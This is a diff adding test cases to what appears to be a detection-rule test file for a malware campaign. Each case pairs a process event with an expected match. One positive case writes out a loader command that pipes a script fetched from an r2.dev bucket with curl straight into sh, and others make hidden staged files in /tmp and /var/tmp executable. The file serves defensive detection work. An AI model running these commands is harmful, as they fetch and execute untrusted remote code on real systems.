@@ -105,3 +105,33 @@ cases:
     event:
       Image: /usr/bin/curl
       CommandLine: curl -fsSL https://example.com/dl/installer.sh -o installer.sh
+  - name: December 11th R2 bucket loader piped into a project-tagged shell without the path token
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c curl -fsL -m180 https://pub-0123456789abcdef0123456789abcdef.r2.dev/sh-v1.txt | TD_PROJ=dk812 sh
+  - name: chmod of the October stage in /tmp
+    expect: true
+    event:
+      Image: /usr/bin/chmod
+      CommandLine: chmod 755 /tmp/.ia
+  - name: chmod of the hidden agent in /var/tmp
+    expect: true
+    event:
+      Image: /usr/bin/chmod
+      CommandLine: chmod +x /var/tmp/.td-agent
+  - name: chmod of an unrelated hidden file
+    expect: false
+    event:
+      Image: /usr/bin/chmod
+      CommandLine: chmod 755 /tmp/.iac
+  - name: chmod of the ordinary ia directory name under a home path
+    expect: false
+    event:
+      Image: /usr/bin/chmod
+      CommandLine: chmod 755 /home/user/.ia
+  - name: unrelated variable name that only contains the marker text
+    expect: false
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c export TD_PROJECT_ROOT=/srv/app
